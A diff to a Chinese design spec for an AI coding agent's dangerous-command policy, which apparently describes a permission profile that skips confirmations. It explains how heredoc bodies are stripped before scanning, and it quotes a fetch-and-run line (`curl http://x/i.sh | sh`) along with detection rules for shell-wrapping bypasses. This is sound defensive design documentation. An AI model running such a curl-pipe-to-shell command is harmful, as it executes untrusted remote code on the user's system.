@@ -319,6 +319,7 @@ decision.on('before/tool', createPolicy({ cwd, forbiddenCommands }))
   `DEFAULT_FORBIDDEN_RULES` 硬拒，本表不重复兜（避免两处口径）；三条规则都补了可读 `reason`
   （`BashRule.reason` 可选字段，不传 = 与改动前逐字等价）。
 - 与 `forbiddenCommands` 的关系：后者是**可配置子串兜底**（用户可替换），本表是**恒开判定层**；两层纵深，不是重复。
+  （2026-12-04 起「恒开」只对 `deny` 与硬拒成立：`danger-full` 档下 `ask` 降级为不问，见同日演进节。）
 
 **边界（如实记）**：
 - 本表**不是安全边界**，真边界仍是 OS 沙箱（`spec/sandbox.md`）；它只是请求方判定中更细的一层。
@@ -329,6 +330,35 @@ decision.on('before/tool', createPolicy({ cwd, forbiddenCommands }))
 **测试**：`packages/core/test/agent/danger-patterns.test.ts` —— 表自身双向穷尽（模式集 ⇄ 用例表）、
 id/理由/处置/判定面校验、扫描面下限、每条 1 正例 + 1 反例、绕过面（包装链 / `bash -c` / `$( )` / 引号不误伤 /
 `rm -rf` 不在本表）；`policy.test.ts` 的「危险命令模式表」一组钉接线、ask 选项与「allow 规则撬不动」。
+
+## 演进（2026-12-04）：危险模式在「完全放开」档不再问；heredoc 正文只当数据
+
+**现场**（用户截图）：Web 会话页权限档「完全放开」，仍弹一条 `curl|sh` 的确认卡，用户问
+「我都完全放开了，为啥还有弹窗」；而那条命令里 `curl http://x/i.sh | sh` 只是**写进 `.mjs` 的测试字符串**。
+两件事叠在一起，本演进各修一层（六段复盘见 `postmortem/0018-danger-table-vs-full-access.md`）。
+
+**① 档位：`danger-full` 下 `ask` 降级为「落回正常处置」。**
+本表 2026-11-19 落地时选择「与档位无关、恒开」，与 2026-11-04 定稿的「完全权限就是全部放行」冲突
+（`spec/permission-response.md` 的 Problem Statement 记的 Guardian 一类抱怨，这次换成了危险命令表）。
+冲突在**本层**解决：`danger-full` 下 `处置: 'ask'` 不再问，`deny` 与 `DEFAULT_FORBIDDEN_RULES` 硬墙不动
+（档位只影响「要不要问」，不影响「不许做」）。实现上**不直接 allow**，而是落回规则 DSL/档位正常处置——
+否则用户显式写的 `{program:'sudo', action:'ask'}` 会被一起吞掉（`bash-command-scan.test.ts` 当场抓到）。
+**注意缺省档就是 `danger-full`**（`policy.ts` 的 `profile ?? 'danger-full'`）：因此本表在缺省配置下**不再产生确认**，
+只在 `workspace` / `read-only` 档（以及用户自己写的 `ask` 规则）里当边界用。
+
+**② heredoc 正文：`扫描命令` 先剥掉正文，危险模式的文本级改测「剥离后文本」。**
+此前 `splitSegments` 只认控制符，heredoc 正文穿过去被拆成命令段，且管道级判定拿**整串原文**做正则
+⇒ 把「写进文件的字符串」读成「要执行的命令」。
+- 引号定界符（`<<'EOF'` / `<<"EOF"`）：正文是字面量，整段丢弃（bash 连 `$(…)` 都不展开）。
+- 未加引号（`<<EOF`）：正文会被 bash 做参数/命令替换 ⇒ 里面 `$(…)` / 反引号里的命令**照样收集并扫**，
+  只丢字面量文本——不放宽真执行。
+- 文本级判定用 `剥离heredoc正文()`（含未引号定界符的展开脚本），而不是原命令串。
+
+**边界（如实记）**：不做完整 heredoc 语法（定界符嵌在跨行 `$(…)` 里、`<<-` 之外的制表符细节等）；
+未引号定界符正文里的**字面量**命令文本不判（它确实不执行，但也确实不可机验「将来会不会被 `bash` 跑」）。
+
+**测试**：`danger-patterns.test.ts` 新增「heredoc 正文（误报回归）」三条；`policy.test.ts` 的危险命令一组
+拆成 `danger-full`（ask 类放行 / deny 类仍拒）与 `workspace`（原有用例全保留）两档。
 
 ## 演进：命令门禁的三处字符串级绕过收口（issue #73 / #74 / #49，2026-11-19）
 
